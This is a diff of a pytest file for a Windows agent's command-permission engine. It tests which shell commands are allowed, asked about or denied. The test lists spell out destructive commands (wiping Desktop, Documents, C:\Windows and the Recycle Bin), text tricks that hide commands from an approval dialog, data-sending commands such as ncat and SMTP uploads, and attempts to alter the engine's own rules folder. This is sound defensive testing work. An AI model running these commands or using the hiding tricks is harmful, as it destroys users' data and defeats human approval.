@@ -1,3 +1,4 @@
+import _winapi
 import os
 import sys
 import time
@@ -172,6 +173,53 @@ def test_file_deny_rules_follow_the_command_into_other_folders(tmp_path, command
     rules = [f"Oku({tmp_path}/Gizli)", f"Oku({tmp_path}/Ali’nin)", f"Sil({tmp_path}/Önemli)"]
     eng = engine(tmp_path / "iş", Mode.BYPASS, deny=rules)
     assert verdict(eng, ActionKind.COMMAND, command.format(tmp_path)) is want
+
+
+@pytest.mark.parametrize(
+    ("command", "want"),
+    [
+        (r"gci {0} -Recurse | gc", ASK),
+        (r"gci {0} -Recurse -Filter *.csv | sls maas", ASK),
+        (r"findstr /s /i maas {0}\*.csv", ASK),
+        (r'cmd /c "dir /s /b {0}"', ASK),
+        (r"cd {0}; gci -Recurse | gc", ASK),
+        (r"$d = '{0}'; gci $d -r | gc", ASK),
+        (r"Copy-Item {0} D:\x -Recurse", ASK),
+        (r"robocopy {0} D:\x /E", ASK),
+        (r"robocopy {0} D:\x /MIR", ASK),
+        (r"Compress-Archive {0} a.zip", ASK),
+        (r"tar -czf a.tgz {0}", ASK),
+        (r"tar.exe -a -c -f a.zip {0}", ASK),
+        (r"tar -C {0} -cf a.tar .", ASK),
+        (r"tar --create -f a.tar {0}", ASK),
+        (r"gc (Join-Path {0} 'Maaş\a.csv')", DENY),
+        (r"gc \\?\{0}\Maaş\a.csv", DENY),
+        (r"gci {0} | gc", ALLOW),
+        (r"sls maas {0}\*.csv", ALLOW),
+        (r"gci {0}\Okul -Recurse | gc", ALLOW),
+        (r"Copy-Item {0}\a.txt D:\x", ALLOW),
+        (r"Remove-Item {0}\Okul\dist -Recurse", ALLOW),
+        (r"cd {0}\Okul; pip install -r a.txt", ALLOW),
+        (r"tar -xzf a.tgz -C {0}", ALLOW),
+        (r"tar -x -z -f a.tgz -C {0}", ALLOW),
+        (r"tar --exclude x -tf {0}\a.tar", ALLOW),
+    ],
+)
+def test_reading_a_whole_folder_reaches_the_denied_one_inside(tmp_path, command, want):
+    documents = tmp_path / "Belgeler"
+    for rule in ("Maaş", "Maaş/**", "Maaş/*.csv"):
+        eng = engine(tmp_path / "iş", Mode.BYPASS, deny=[f"Oku({documents}/{rule})"])
+        assert verdict(eng, ActionKind.COMMAND, command.format(documents)) is want, rule
+    eng = engine(tmp_path / "iş", Mode.BYPASS, deny=[f"Sil({documents}/Maaş)"])
+    assert verdict(eng, ActionKind.COMMAND, command.format(documents)) is (ASK if want is DENY else ALLOW)
+
+
+def test_working_folder_above_a_denied_one(tmp_path):
+    eng = engine(tmp_path, Mode.BYPASS, deny=[f"Oku({tmp_path}/Maaş)"])
+    for command in ("gci -Recurse | gc", "gci -r *.csv | sls maas", "Copy-Item . D:\\x -Recurse"):
+        assert verdict(eng, ActionKind.COMMAND, command) is ASK, command
+    for command in ("git status", "Remove-Item dist -Recurse", "Copy-Item proje D:\\x -Recurse", "npm i -r"):
+        assert verdict(eng, ActionKind.COMMAND, command) is ALLOW, command
 
 
 def test_folder_rule_does_not_cover_files_that_run_or_hold_secrets(tmp_path):
@@ -362,6 +410,8 @@ BLOCKED = [
     "Get-Process doti-pencere | Stop-Process", "Stop-Process -Name doti-pencere",
     # kodla silme
     r'gci "$HOME\Desktop" | % { [IO.File]::Delete($_.FullName) }', r'cd ~; (Get-Item Desktop).Delete($true)',
+    r"gci ~\Downloads | sort Length -desc | select -First 5 | Remove-Item",
+    r"gci ~\Downloads | group Extension | % { $_.Group | Remove-Item }",
     r'$d = Join-Path $HOME "Desktop"; [IO.Directory]::Delete($d, $true)',
     r'$fso = New-Object -ComObject Scripting.FileSystemObject; $fso.DeleteFolder("$HOME\Desktop")',
     f"""python -c "from pathlib import Path; [f.unlink() for f in Path(r'{DESKTOP}').iterdir()]" """,
@@ -384,6 +434,7 @@ BLOCKED = [
     '$p = @{ Path = "$HOME\\Desktop"; Recurse = $true }\nRemove-Item @p',
     r'$p = @{ Recurse = $true }; gci "$HOME\Desktop" | Remove-Item @p', "Remove-Item @bilinmiyor",
     r'$o = "/MIR", "/R:1"; robocopy C:\bos "$HOME\Documents" $o',
+    r"robocopy C:\bos ${env:USERPROFILE}\Documents /MIR", r"cd ${HOME}; Remove-Item Documents -Recurse",
     r'$a = @("C:\bos", "$HOME\Documents", "/MIR"); robocopy @a',
     r'$a = "C:\bos $HOME\Desktop /MIR"; Start-Process robocopy -ArgumentList $a',
     # sonunda açıklama olan betik
@@ -401,6 +452,14 @@ BLOCKED = [
     'Start-Process format.com -ArgumentList "D:", "/Q"', "format D:\\",
     # onay penceresinde görünmeyecek metin
     "Get-Date #\x1b]\ncalc\n#\x07 tarih", "Get-Date # not: \rcalc", "dir \u202e",
+    # toplu iş dosyasında satırı göstermeyen @
+    r'cmd /c "@rd /s /q %USERPROFILE%\Desktop"', r'cmd /c "@del /f /s /q C:\Users\*"',
+    r'cmd /c "for /d %i in (%USERPROFILE%\Desktop\*) do @rd /s /q "%i""',
+    "@'\n@echo off\n@rd /s /q \"%USERPROFILE%\\Desktop\"\n'@ | Set-Content t.bat; .\\t.bat",
+    'cmd /c "@doti izin ekle x"',
+    # çift tırnak içindeki `n yazılan betikte yeni satırdır
+    'Set-Content t.ps1 "Write-Host a`nRemove-Item C:\\Windows -Recurse"; .\\t.ps1',
+    'Set-Content t.bat "@echo off`r`nrd /s /q C:\\Windows"',
 ]  # fmt: skip
 
 
@@ -488,6 +547,48 @@ HARMLESS = [
     r"gci C:\ -Directory 2>$null", "gci |\n  Select-Object Name,\n    Length",
     "Get-Process chrome | Stop-Process",
     r'Compress-Archive "$HOME\Desktop\Foto\*" foto.zip', 'Add-Content notlar.txt "%50 indirim"',
+    # kullanıcı klasöründeki artık dosyalar ve bir projenin içi
+    r"Remove-Item $HOME\Downloads\*.crdownload, $HOME\Desktop\*.bak", r"del /s /q %USERPROFILE%\*.log",
+    r"gci $HOME\Documents\*.tmp -Recurse | Remove-Item", r"Remove-Item $HOME\Desktop\proje\build\*.o",
+    r'cd "$HOME\Desktop\proje"; rm *.pyc -Recurse', r'Remove-Item "$HOME\Downloads\Film [2024].mkv"',
+    # listenin kendisini yazan, içini değil
+    r"gci $HOME\Documents -Recurse | Out-File liste.txt", r"gci ~\Desktop | Set-Content -Path liste.txt",
+    r'gci ~\Documents -r | % FullName | Out-File -Encoding utf8 "$HOME\Desktop\liste.txt"',
+    r"gci .\src -Recurse -Filter *.md | % { (gc $_) -replace 'a', 'b' | Set-Content $_.FullName }",
+    r'foreach ($f in gci .\src) { Set-Content $f.FullName "x" }', r"'a' | Set-Content $HOME\Desktop\a.txt",
+    # kullanıcı klasörüne ya da onun bir parçasını taşıma
+    r"Move-Item .\rapor.docx $HOME\Documents", r"mv a.txt, b.txt ~\Desktop", r"move /y a.txt ~\Desktop",
+    r"Move-Item -Destination $HOME\Desktop -Path .\a.txt", r"Rename-Item $HOME\Desktop\eski yeni",
+    r"gci ~\Downloads -Filter *.pdf | Move-Item -Destination ~\Documents\PDF",
+    r"gci ~\Downloads -File | % { Move-Item $_.FullName (Join-Path $HOME $_.Extension) }",
+    r"gci *.jpeg | Rename-Item -NewName { $_.Name -replace 'jpeg', 'jpg' }", "Move-Item $kaynak D:\\x",
+    r"robocopy .\src D:\Yedek /E /MOVE", r"robocopy $HOME\Downloads D:\Pdf *.pdf /MOV", "git mv a.txt b.txt",
+    r"foreach ($f in gci ~\Downloads -File) { Move-Item $f D:\x }",
+    r"foreach ($f in gci ~\Pictures) { Rename-Item $f ('x_' + $f.Name) }",
+    r"Move-Item $env:USERPROFILE\Downloads\*.pdf D:\Pdf", r'$k = ".\src"; robocopy "$k" D:\Yedek /E /MOVE',
+    # seçilmiş ya da gruplanmış dosyaları taşıma
+    r"gci ~\Downloads | sort Length -desc | select -First 5 | Move-Item -Destination D:\Buyuk",
+    r"gci ~\Downloads | Out-GridView -PassThru | Move-Item -Destination D:\x",
+    r'gci ~\Downloads -File | Group-Object Extension | % { mkdir "$HOME\Downloads\$($_.Name)" -Force; '
+    r'$_.Group | Move-Item -Destination "$HOME\Downloads\$($_.Name)" }',
+    r"$b = gci ~\Downloads | sort Length | select -Last 3; $b | Move-Item -Destination D:\Buyuk",
+    r"foreach ($g in gci ~\Downloads | group Extension) { $g.Group | Move-Item -Destination D:\$($g.Name) }",
+    r'$k = "$HOME\Downloads"; gci $k -File | group Extension | % { $h = "$k\$($_.Name)"; mkdir $h -Force; '
+    r"$_.Group | Move-Item -Destination $h }",
+    r"gci ~\Downloads -File | group Extension | % { $_.Group | mv -Destination (Join-Path D:\Pdf $_.Name) }",
+    # Geri Dönüşüm Kutusu'nun adı geçiyor ama boşaltılmıyor
+    'rg "shell32.SHEmptyRecycleBinW" src',
+    "Get-Command Clear-RecycleBin", "Get-Help Clear-RecycleBin -Full", "gcm Clear-RecycleBin",
+    "sls Clear-RecycleBin *.ps1", "rg Clear-RecycleBin src", "git log --grep Clear-RecycleBin",
+    'echo "Clear-RecycleBin çöpü boşaltır"', 'git commit -m "Clear-RecycleBin sorulur"',
+    "rg SHEmptyRecycleBin src", r"gci 'C:\$Recycle.Bin' -Force",
+    'robocopy D:\\ E:\\Yedek /E /XD "$RECYCLE.BIN" "System Volume Information"',
+    r"robocopy .\src D:\Yedek /MIR /XD node_modules $RECYCLE.BIN",
+    "(New-Object -ComObject Shell.Application).Namespace(10).Items() | select Name",
+    # tek dosyaya ya da projenin içine yazma
+    r"Set-Content .\log\*.txt ''", "Set-Content a.txt '* madde'",
+    r"gci .\src -r | % { [IO.File]::WriteAllText($_.FullName, 'x') }",
+    r"[IO.File]::WriteAllText($HOME + '\Desktop\a.txt', 'x')",
 ]  # fmt: skip
 
 
@@ -500,6 +601,47 @@ def test_ordinary_commands_are_not_blocked(tmp_path, command):
     assert got.verdict is ALLOW, got.reason
     for mode in (Mode.NORMAL, Mode.EDITS):
         assert verdict(engine(tmp_path, mode), ActionKind.COMMAND, command) is ASK
+
+
+@pytest.mark.parametrize(
+    "change",
+    [r"-replace 'a',''", r"-replace '\s+$',''", "-replace \"`t\",'    '", r"-replace '\\','/'", "-split ' '"],
+)
+def test_text_edited_in_a_project_is_not_taken_for_a_folder(change):
+    loop = f"gci .\\proje -Recurse -Filter *.py | % {{ (gc $_.FullName) {change} | Set-Content $_.FullName }}"
+    for cwd in (HOME, DESKTOP):
+        assert verdict(engine(cwd, Mode.BYPASS), ActionKind.COMMAND, loop) is ALLOW
+        assert verdict(engine(cwd, Mode.BYPASS), ActionKind.COMMAND, loop.replace(".\\proje", ".")) is ASK
+    loop = f"gci .\\proje | % {{ $t = (gc $_) {change}; if ($t -ne '') {{ Set-Content $_.FullName $t }} }}"
+    assert verdict(engine(DESKTOP, Mode.BYPASS), ActionKind.COMMAND, loop) is ALLOW
+    assert verdict(engine(DESKTOP, Mode.BYPASS), ActionKind.COMMAND, loop.replace(".\\proje", "~")) is ASK
+
+
+def test_filter_or_value_of_a_command_is_not_the_file_it_writes(tmp_path):
+    for command in (
+        r"gci src -r *.py | % { $t = gc $_ -Raw; [IO.File]::WriteAllText($_.FullName, $t.Trim()) }",
+        "Set-Content -Value (gci *.txt) -Path liste.txt",
+        r'$d = "$HOME\Documents"; Set-Content "$d\proje\*.txt" ' + "''",
+    ):
+        assert verdict(engine(DESKTOP, Mode.BYPASS), ActionKind.COMMAND, command) is ALLOW, command
+    for command in (
+        "dir *.txt | select Name | % { '' > $_.FullName }",
+        "gci a.txt, *.docx | Set-Content -Value ''",
+        "gci src, '*' | Set-Content -Value ''",
+        "Set-Content (gci a.txt,*.docx) ''",
+        "Set-Content (gci -Recurse) ''",
+        "foreach ($f in (gci a.txt) + (gci *.docx)) { Set-Content $f '' }",
+    ):
+        assert verdict(engine(DESKTOP, Mode.BYPASS), ActionKind.COMMAND, command) is ASK, command
+
+
+def test_listing_of_its_own_starts_over_inside_a_condition(tmp_path):
+    command = f'if (Test-Path D:\\x) {{ gci "{DESKTOP}" | Remove-Item -Recurse }}'
+    assert verdict(engine(tmp_path, Mode.BYPASS), ActionKind.COMMAND, command) is DENY
+    command = f"foreach ($d in '{DESKTOP}','{HOME}\\Documents') {{ gci \"$d\\*\" -r | Remove-Item -Recurse }}"
+    assert verdict(engine(tmp_path, Mode.BYPASS), ActionKind.COMMAND, command) is DENY
+    command = f'if (Test-Path D:\\x) {{ gci "{DESKTOP}" -Filter *.tmp | Remove-Item }}'
+    assert verdict(engine(tmp_path, Mode.BYPASS), ActionKind.COMMAND, command) is ASK
 
 
 @pytest.mark.parametrize(
@@ -538,6 +680,89 @@ def test_ordinary_commands_are_not_blocked(tmp_path, command):
         "$d = [Environment]::GetFolderPath('Desktop'); [IO.Directory]::Delete($d, $true)",
         "$d = [Environment]::GetFolderPath('Desktop'); gci $d | % { $_.Delete() }",
         f'forfiles /p "{DESKTOP}" /d -30 /c "cmd /c del @path"',
+        # kullanıcı klasöründe jokerle birden çok dosya
+        r"Remove-Item $HOME\Documents\*.docx",
+        r"Remove-Item $HOME\Desktop\*\* -Recurse",
+        r"Remove-Item $HOME\Documents\[a-z]* -Recurse",
+        r"Clear-Content $HOME\Documents\*.docx",
+        r"cd ~\Documents; del *.docx,*.xlsx",
+        r"del *.tmp, $HOME\Pictures\*.jpg",
+        r'cmd /c "del /s /q %USERPROFILE%\*.docx"',
+        r"gci ~\Documents\*.docx -Recurse | Remove-Item",
+        r"gci ~\Pictures\IMG_????.jpg | % { Remove-Item $_.FullName }",
+        "npx rimraf ~/Documents/*/*.pdf",
+        "python -c \"import glob, os; [os.remove(f) for f in glob.glob('C:/Users/*/Desktop/*/*')]\"",
+        # Geri Dönüşüm Kutusu ve silmeden yok etme
+        "Clear-RecycleBin -Force",
+        'powershell -c "Clear-RecycleBin -Confirm:$false"',
+        "powershell Clear-RecycleBin -Force",
+        "[void](Clear-RecycleBin -Force)",
+        "try { & 'Clear-RecycleBin' -Force } catch {}",
+        r"Set-Content bosalt.ps1 'Clear-RecycleBin'; .\bosalt.ps1",
+        "echo Clear-RecycleBin | iex",
+        r"Remove-Item 'C:\$Recycle.Bin' -Recurse -Force",
+        r"rd /s /q 'C:\$Recycle.Bin'",
+        "(New-Object -ComObject Shell.Application).Namespace(10).Items() | % { Remove-Item $_.Path }",
+        "$s = New-Object -Com Shell.Application; $s.Namespace(0xA).Items() | % { $_.InvokeVerb('delete') }",
+        "rundll32.exe shell32.dll,SHEmptyRecycleBin",
+        "Clear-RecycleBin D -Force",
+        "& (Get-Command Clear-RecycleBin) -Force",
+        "$c = Get-Command Clear-RecycleBin; & $c -Force",
+        "gcm Clear-RecycleBin | iex",
+        "gcm Clear-RecycleBin | % { & $_ -Force }",
+        "$o = @(Clear-RecycleBin\nGet-Volume)",
+        'python -c "import ctypes; ctypes.windll.shell32.SHEmptyRecycleBinW(None, None, 7)"',
+        "$s = New-Object -Com Shell.Application; $s.Namespace(0x0a).Items() | % { Remove-Item $_.Path }",
+        r"gci $HOME\Documents -Recurse -File | Set-Content -Value ''",
+        r"gci $HOME\Documents -Recurse -File | % { Set-Content $_.FullName '' }",
+        r"foreach ($f in gci ~\Documents -Recurse) { Set-Content -Value '' -Path $f.FullName }",
+        r"gci ~\Documents -Recurse -Filter *.docx | Out-File -Encoding utf8",
+        r"powershell -c 'gci ~\Documents -r | Set-Content -Value x'",
+        r"Set-Content $HOME\Documents\*.docx ''",
+        r"Set-Content -Path $HOME\Documents\* -Value ''",
+        r"Set-Content (gci $HOME\Documents -Recurse) ''",
+        r"Set-Content @(gci $HOME\Documents) ''",
+        r"Set-Content (gci $HOME\Documents -Recurse | ? Extension -eq '.txt').FullName ''",
+        r"Set-Content -Value (Get-Date) -Path (gci $HOME\Documents)",
+        r'foreach ($d in "~\Desktop","~\Documents") { gci "$d\*.docx" | % { Set-Content $_.FullName "" } }',
+        r'$d = "$HOME\Documents"; Set-Content "$d\*" ' + "''",
+        r'$d = "$HOME\Documents"; Set-Content $d\*.docx ' + "''",
+        r"gci $HOME\Documents -r -File | % { [System.IO.File]::WriteAllText($_.FullName, '') }",
+        r"foreach ($f in gci ~\Documents) { [IO.File]::WriteAllBytes($f.FullName, $bos) }",
+        r"""powershell -c "gci ~\Documents | % { [IO.File]::WriteAllText($_.FullName, '') }" """,
+        # kullanıcı ya da sistem klasörünün tamamını taşıma
+        r"Move-Item $HOME\Documents D:\eski",
+        r"Move-Item -Destination D:\eski -Path $HOME\Desktop\*",
+        r"mv a.txt, ~\Desktop D:\eski",
+        r'cmd /c "move %USERPROFILE%\Documents D:\eski"',
+        r"cd ~; ren Documents Eski",
+        r"Rename-Item C:\Windows Windows2",
+        r"gci ~\Documents | Move-Item -Destination D:\eski",
+        r"robocopy $HOME\Documents D:\eski /E /MOVE",
+        r"robocopy $HOME\Documents D:\eski *.* /MOV",
+        r"Move-Item $env:USERPROFILE\Desktop D:\eski",
+        r"Move-Item ${env:USERPROFILE}\Documents D:\eski",
+        r"Move-Item -Path $env:USERPROFILE\Documents\* -Destination D:\eski",
+        r"Move-Item $env:SystemRoot\System32 D:\eski",
+        r"gci ${HOME}\Documents | Move-Item -Destination D:\eski",
+        r"Rename-Item $env:USERPROFILE\Documents Eski",
+        r"robocopy $env:USERPROFILE\Documents D:\eski /E /MOVE",
+        r"gci $env:USERPROFILE\Documents | Move-Item -Destination D:\eski",
+        r'$k = "$env:USERPROFILE\Documents"; $h = "D:\eski"; robocopy "$k" "$h" /E /MOVE',
+        r'$k = "$env:USERPROFILE\Documents"; Move-Item -Path "$k\*" -Destination D:\eski',
+        r'$k = "~\Desktop"; gci "$k" | Move-Item -Destination D:\eski',
+        r"gci ~\Downloads | select FullName | Move-Item -Destination D:\eski",
+        r"if (Test-Path D:\eski) { gci ~\Documents | Move-Item -Destination D:\eski }",
+        r"foreach ($k in '~\Documents','~\Desktop') { gci $k | Move-Item -Destination D:\hepsi }",
+        r"foreach ($k in gci ~\Documents -Directory) { gci $k.FullName | Move-Item -Destination D:\hepsi }",
+        r"gci ~\Documents -Directory | % { cd $_.FullName; gci * | Move-Item -Destination D:\hepsi }",
+        r'gci ~\Desktop | % { $_ | Move-Item -Destination "D:\eski\$($_.Name)" }',
+        r'foreach ($f in gci ~\Desktop) { $f | Move-Item -Destination "D:\eski\$($f.Name)" }',
+        # seçim yapmayan seçim
+        r"gci ~\Documents | select -Skip 0 | Move-Item -Destination D:\eski",
+        r"gci ~\Documents | select * -First 9999 | Move-Item -Destination D:\eski",
+        r"gci ~\Documents | group PSIsContainer | % Group | Move-Item -Destination D:\eski",
+        r"gci ~\Downloads | select -First 1 | % { gci ~\Documents | Move-Item -Destination D:\eski }",
         # yalnızca yazılan metin en çok sorulur
         'git commit -m "docs: rm / del farkı"',
     ],
@@ -584,11 +809,13 @@ def test_command_visiting_many_folders_is_asked_without_a_long_wait(tmp_path):
             f"cd C:\\r{i}\n" + "\n".join(f'Write-Host "{i} rm {j}"' for j in range(20)) for i in range(18)
         ),
         "\n".join(f'Add-Content a.md "rm {i} oldu"' for i in range(1000)),
+        "wmic shadowcopy " * 1200,
+        "\n".join(f"gci .\\v{i} | % {{ Copy-Item $_.FullName D:\\y -Recurse }}" for i in range(250)),
     ],
-    ids=["doti", "secenek", "klasor-ve-metin", "metin"],
+    ids=["doti", "secenek", "klasor-ve-metin", "metin", "wmic", "kopya"],
 )
 def test_repetitive_command_does_not_block_the_interface(tmp_path, command):
-    eng = engine(tmp_path, deny=["Komut(git push*)"])
+    eng = engine(tmp_path, deny=["Komut(git push*)", "Oku(~/gizli)"])
     start = time.perf_counter()
     assert verdict(eng, ActionKind.COMMAND, command) is ASK
     assert time.perf_counter() - start < 1.5
@@ -601,10 +828,55 @@ def test_repetitive_command_does_not_block_the_interface(tmp_path, command):
         ('ren "C:\\Users\\a\\AppData\\Local\\Doti\\" eski', True),
         ("Get-ChildItem C:\\Users\\a\\AppData\\Local\\Doti", False),
         ("Move-Item a.txt C:\\Users\\a\\AppData\\Local\\Temp", False),
+        ("Expand-Archive a.zip C:\\Users\\a\\AppData\\Local\\Doti -Force", True),
+        ("robocopy .\\yeni C:\\Users\\a\\AppData\\Local\\Doti /E", True),
+        ("Copy-Item .\\yeni\\v3 C:\\Users\\a\\AppData\\Local\\Doti -Recurse", True),
+        ("gci C:\\Users\\a\\AppData\\Local\\Doti -r -Filter a.json | Set-Content -Value x", True),
+        ("Set-Content C:\\Users\\a\\AppData\\Local\\Do*\\v3\\ayarlar.json x", True),
+        ("Set-Content C:\\Users\\a\\AppData\\Local\\Doti\\v?\\ayarlar.json x", True),
+        ("gci C:\\Users\\a\\AppData\\Local\\*\\*", False),
+        ("Copy-Item C:\\Users\\a\\Belgeler\\*.txt D:\\x; dir C:\\Users\\a\\AppData\\Local\\*", False),
+        # yalnızca listeleyip başka bir dosyaya yazma
+        (r"gci {doti} | Out-File liste.txt", False),
+        (r"gci {doti} -r | measure Length -sum | Out-File -Encoding utf8 $env:TEMP\boyut.txt", False),
+        (r"gci {doti} | ? { $_.Length -gt 1 } | Set-Content -Path 'D:\bir yer\liste.txt' -Force", False),
+        (r"Set-Content liste.txt (gci {doti} -Name)", False),
+        (r"gci {doti} | Out-File $yer", True),
+        (r"gci {doti} -r | Out-File", True),
+        (r"gci {doti} -r | % { Set-Content $_.FullName x }", True),
+        (r"gci {doti} | Out-File {doti}\liste.txt", True),
+        (r"gci {doti} | Out-File \\?\{doti}\liste.txt", True),
+        (r"cd {doti}; gci | Out-File liste.txt", True),
+        (r"$d = '{doti}'; cd $d\v3; gci | Out-File ayarlar.json", True),
+        (r"Set-Content a.json (cd C:\Users\a\AppData\Local\Do*\v3)", True),
+        (r"subst q: {doti}; echo x | Set-Content q:\v3\ayarlar.json", True),
+        (r"echo x | Set-Content x -Path C:\Users\a\AppData\Local\Do*\v3\ayarlar.json", True),
+        (r"gci {doti} | Out-File liste.txt; Move-Item {doti} D:\x", True),
+        # > ile yazma ve .NET ile taşıma
+        (r"gci {doti} > liste.txt", False),
+        (r"dir {doti} 2>$null | Out-File liste.txt", False),
+        (r"cmd /c tree {doti} /f 2>&1", False),
+        (r"tree {doti} >> 'D:\bir yer\liste.txt'", False),
+        (r"if (Test-Path {doti}) { echo var > liste.txt }", False),
+        (r"npm run build > build.log; dir {doti}", False),
+        (r"$y = '{doti}'; gci $y > liste.txt", False),
+        (r"cd {doti}; dir > D:\liste.txt", False),
+        (r"cd {doti}; dir > liste.txt", True),
+        (r"rg hata C:\Users\a\AppData\Local\*\*\*.log > hatalar.txt", False),
+        (r'cmd /c "tree {doti} /f" > agac.txt', False),
+        (r"echo x > C:\Users\a\AppData\Local\Do*\v3\ayarlar.json", True),
+        (r"gci {doti} | Out-File a.txt; echo x > {doti}\*\ayarlar.json", True),
+        (r"gci {doti} -r | % { Set-Content a.txt x; echo x > $_.FullName }", True),
+        (r"gci {doti} > $yer", True),
+        (r"gci {doti} -r | % MoveTo D:\x", True),
+        (r"gci {doti} -r | % MoveTo D:\x | Out-File log.txt", True),
+        (r"gci {doti} -r | % { $_.MoveTo('D:\x') }", True),
+        (r"[IO.Directory]::Move('{doti}', 'D:\x')", True),
     ],
 )
-def test_folder_that_holds_the_rules_cannot_be_moved_away(command, blocked):
+def test_folder_that_holds_the_rules_cannot_be_changed(command, blocked):
     paths = ProtectedPaths(Path("C:/Users/a/AppData/Local/Doti/v3"))
+    command = command.replace("{doti}", r"C:\Users\a\AppData\Local\Doti")
     assert (check_command(command, Path("C:/proje"), paths) is not None) == blocked
 
 
@@ -652,6 +924,7 @@ def test_whole_install_folder_is_protected(tmp_path, monkeypatch):
         r'cmd /c "cd /d {doti} && unins000.exe /VERYSILENT"',
         r'$d = "{doti}\doti.exe"; & $d --kaldir anahtarlar',
         r"Set-Alias d {doti}\doti.exe; d anahtar sil openai",
+        r"Set-Content {doti}\..\D?ti\_internal\app.js x",
     ],
 )
 def test_commands_cannot_change_the_installed_program(tmp_path, monkeypatch, command):
@@ -835,6 +1108,23 @@ def test_similar_word_is_not_a_local_only_folder(tmp_path):
     eng = engine(tmp_path, Mode.BYPASS, local_only=[str(tmp_path / "alt" / "Ev")])
     elsewhere = Action(ActionKind.COMMAND, "echo evet", "", cwd=Path(r"C:\projeler"))
     assert eng.decide([elsewhere], cloud=True).verdict is ALLOW
+
+
+@pytest.mark.parametrize(
+    "command", [r"gc .\arsiv\a.txt", "cd arsiv; gc a.txt", r"gc arsiv\*", "cp arsiv D: -r"]
+)
+def test_link_to_a_closed_folder_is_followed_in_a_command(tmp_path, command):
+    closed, folder = tmp_path / "Ozel", tmp_path / "is"
+    closed.mkdir()
+    folder.mkdir()
+    (closed / "a.txt").write_text("x", encoding="utf-8")
+    _winapi.CreateJunction(str(closed), str(folder / "arsiv"))
+    local = engine(folder, Mode.BYPASS, local_only=[str(closed)])
+    assert verdict(local, ActionKind.COMMAND, command, cloud=True) is DENY
+    note(local, ActionKind.COMMAND, command)
+    assert local.touched_local_only
+    denied = engine(folder, Mode.BYPASS, deny=[f"Oku({closed})"])
+    assert verdict(denied, ActionKind.COMMAND, command) in (DENY, ASK)
 
 
 def test_downloading_with_a_command_counts_as_web_content(tmp_path):
@@ -1131,7 +1421,9 @@ def test_yes_that_did_not_mention_other_links_covers_one(tmp_path):
     eng = engine(tmp_path)
     eng.links.show(["https://kotu.test/", "https://kotu.test/4"])
     note(eng, ActionKind.READ)
-    eng.note_approved([Action(ActionKind.APP, "https://kotu.test/", "")])
+    opening = Action(ActionKind.APP, "https://kotu.test/", "")
+    assert "veri taşıyabilir" in eng.decide([opening]).reason
+    eng.note_approved([opening])
     assert page(eng, "https://kotu.test/4") is ASK
 
 
@@ -1295,6 +1587,55 @@ def test_local_only_content_cannot_leave_through_a_page_or_a_tool(tmp_path):
     assert verdict(eng, ActionKind.APP, tmp_path / "sayfa.html") is ASK
 
 
+@pytest.mark.parametrize(
+    "command",
+    ["git push", "git commit -am x; git push origin main", "git -C ..\\x fetch", "git clone git@a.test:x/y",
+     "git remote update", "gh gist create a.txt", "gh pr create --fill", "npm publish", "yarn publish",
+     "pnpm.cmd publish --access public", "twine upload dist/*", "aws s3 cp a.txt s3://kova/",
+     "az storage blob upload -f a.txt", "gcloud storage cp a.txt gs://kova", "gsutil cp a.txt gs://kova",
+     "rclone copy a.txt uzak:x", "rsync a.txt ali@a.test:x", "docker push ali/x", "telnet a.test 80",
+     "Send-MailMessage -To a@a.test -Attachments a.txt -SmtpServer smtp.a.test", "type a.txt | ncat a.test 1",
+     "nc a.test 80", "start mailto:a@a.test?body=maas", r"Copy-Item a.txt \\sunucu\paylasim",
+     "python -m twine upload dist/*", "py -3 -m twine upload dist/*", "Copy-Item a.txt //sunucu/paylasim/x",
+     r"Copy-Item a.txt -Destination:\\sunucu\paylasim", r"Copy-Item a.txt FileSystem::\\sunucu\paylasim",
+     r'net use Z: "\\sunucu\paylasim"', "Copy-Item a.txt '//sunucu/pay/x'", "echo x > //sunucu/pay/a.txt",
+     'cmd /c "copy a.txt //sunucu/pay"', "cd //sunucu/pay; cp C:\\a.txt .",
+     "gc a.txt | tee //sunucu/pay/a.txt",
+     "gc a.txt | Export-Csv //sunucu/pay/a.csv", "Set-Content -Value (gc a.txt).Trim() -Path //sunucu/pay/a",
+     "uv run twine upload dist/*", "uvx twine upload dist/*",
+     "python -m twine --no-color upload dist/*", "cmd /c git push", 'powershell -c "git push"'],
+)  # fmt: skip
+def test_command_that_sends_data_is_asked_after_local_only_content(tmp_path, command):
+    eng = engine(tmp_path, Mode.BYPASS, local_only=[str(tmp_path / "Ozel")])
+    saved = engine(tmp_path, local_only=[str(tmp_path / "Ozel")], allow=[f"Komut({command})"])
+    for one in (eng, saved):
+        assert verdict(one, ActionKind.COMMAND, command) is ALLOW
+        note(one, ActionKind.READ, tmp_path / "Ozel" / "a.txt")
+        got = one.decide([Action(ActionKind.COMMAND, command, "")])
+        assert got.verdict is ASK
+        assert "internete" in got.reason
+
+
+def test_local_work_is_not_asked_after_local_only_content(tmp_path):
+    eng = engine(tmp_path, Mode.BYPASS, local_only=[str(tmp_path / "Ozel")])
+    note(eng, ActionKind.READ, tmp_path / "Ozel" / "a.txt")
+    for command in (
+        "npm test", "python betik.py", "dir", "git status", "git add -A; git commit -m 'az değişti'",
+        "git log --grep push", "npm run publish-docs", "npm run build", "docker ps", "docker build -t x .",
+        'Write-Host "az kaldı"', "Set-Content aws.txt x", r"Copy-Item a.txt D:\Yedek", "git remote -v",
+        r"Set-Content a.json '{\"yol\": \"C:\\Users\\x\"}'", r"sls '\\w+\\s' a.txt", "twine check dist/*",
+        r"dir \\localhost\c$\x", "gh --version",
+        r"dir //localhost/c$/x", "python -m twine check dist/*", "Select-Xml -Path a.xml -XPath '//kitap/ad'",
+        "python -c 'print(7 // 2)'", r"Set-Content a.json '{yol:\"C:\\Users\\x\"}'", "cscript //nologo a.vbs",
+        "Set-Content a.js \"a = 1; //sil/ekle\"", "Set-Content a.cs 'x //todo/sonra'", "rg //div/span src",
+        'python -c "print(10 //x/y)"', "Set-Content a.js '//sil/ekle'", "uvx twine check dist/*",
+        'Add-Content linkler.txt "//cdn.test/npm/x.js"',
+    ):  # fmt: skip
+        assert verdict(eng, ActionKind.COMMAND, command) is ALLOW, command
+    assert verdict(eng, ActionKind.APP, "mailto:a@b.test?body=maas") is ASK
+    assert verdict(eng, ActionKind.APP, "ms-settings:display") is ALLOW
+
+
 def test_saved_address_covers_only_itself(tmp_path):
     url = "https://site.test/Al?d=1"
     eng = engine(tmp_path)
@@ -1303,6 +1644,22 @@ def test_saved_address_covers_only_itself(tmp_path):
     assert page(eng, url) is ALLOW
     assert page(eng, "https://site.test/al?d=1") is ASK
     assert page(eng, "https://site.test/Alxd=1") is ASK
+
+
